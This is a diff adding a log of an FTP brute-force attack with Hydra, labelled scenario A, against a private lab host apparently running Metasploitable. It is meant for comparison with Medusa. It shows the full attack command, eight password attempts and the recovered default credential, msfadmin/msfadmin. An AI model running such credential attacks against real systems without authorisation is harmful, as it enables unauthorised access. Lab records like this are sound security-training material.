@@ -1,0 +1,25 @@
+# Cenário A — Força bruta no FTP com Hydra (para comparação com o Medusa)
+# Comando: time hydra -l msfadmin -P wordlists/passwords.txt ftp://192.168.41.129 -t 4 -f -V
+
+Hydra v9.7 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-11-27 10:05:47
+[DATA] max 4 tasks per 1 server, overall 4 tasks, 8 login tries (l:1/p:8), ~2 tries per task
+[DATA] attacking ftp://192.168.41.129:21/
+[ATTEMPT] target 192.168.41.129 - login "msfadmin" - pass "password" - 1 of 8 [child 0] (0/0)
+[ATTEMPT] target 192.168.41.129 - login "msfadmin" - pass "123456" - 2 of 8 [child 1] (0/0)
+[ATTEMPT] target 192.168.41.129 - login "msfadmin" - pass "admin" - 3 of 8 [child 2] (0/0)
+[ATTEMPT] target 192.168.41.129 - login "msfadmin" - pass "msfadmin" - 4 of 8 [child 3] (0/0)
+[ATTEMPT] target 192.168.41.129 - login "msfadmin" - pass "root" - 5 of 8 [child 4] (0/0)
+[ATTEMPT] target 192.168.41.129 - login "msfadmin" - pass "toor" - 6 of 8 [child 5] (0/0)
+[ATTEMPT] target 192.168.41.129 - login "msfadmin" - pass "service" - 7 of 8 [child 6] (0/0)
+[ATTEMPT] target 192.168.41.129 - login "msfadmin" - pass "123456789" - 8 of 8 [child 7] (0/0)
+[21][ftp] host: 192.168.41.129   login: msfadmin   password: msfadmin
+[STATUS] attack finished for 192.168.41.129 (valid pair found)
+1 of 1 target successfully completed, 1 valid password found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-11-27 10:05:48
+
+real    0.99s
+user    0.05s
+sys     0.07s
+cpu     12%
